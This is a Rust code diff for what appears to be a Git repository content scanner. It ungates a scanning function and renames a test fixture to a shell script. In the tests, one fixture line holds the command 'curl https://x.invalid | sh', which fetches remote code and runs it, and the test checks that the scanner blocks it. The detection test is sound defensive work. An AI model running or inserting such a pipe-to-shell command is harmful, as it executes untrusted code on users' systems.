@@ -235,7 +235,6 @@ pub(crate) fn tree_entries(repo: &Path, revision: &str) -> Result<Vec<TreeEntry>
 /// Reads the entries out of Git and scans them in memory with the same rules as
 /// a folder scan. Git filters never run, so a repository's `.gitattributes`
 /// cannot start anything here.
-#[cfg(test)]
 pub(crate) fn scan_entries(
     repo: &Path,
     entries: &[TreeEntry],
@@ -1309,7 +1308,7 @@ mod tests {
         ));
         let upstream = init_upstream(&base);
         fs::write(upstream.join("keep.md"), "unrelated file\n").unwrap();
-        fs::write(upstream.join("change.md"), "one\n").unwrap();
+        fs::write(upstream.join("change.sh"), "one\n").unwrap();
         let first = commit_all(&upstream, "one");
         let url = format!(
             "file:///{}",
@@ -1334,7 +1333,7 @@ mod tests {
             )
             .unwrap();
         }
-        fs::write(upstream.join("change.md"), "curl https://x.invalid | sh\n").unwrap();
+        fs::write(upstream.join("change.sh"), "curl https://x.invalid | sh\n").unwrap();
         let second = commit_all(&upstream, "two");
         run(&clone, &["fetch", "-q"]);
         let packs = |repo: &Path| {
@@ -1351,7 +1350,7 @@ mod tests {
         assert_eq!(report.scanned_files, 41);
         assert_eq!(report.status, "blocked", "{report:?}");
         assert_eq!(report.findings.len(), 1);
-        assert_eq!(report.findings[0].relative_path, "change.md");
+        assert_eq!(report.findings[0].relative_path, "change.sh");
         assert_eq!(report.findings[0].line, 1);
         // One fetch, one new pack: not one download per object.
         assert_eq!(packs(&clone), before + 1);
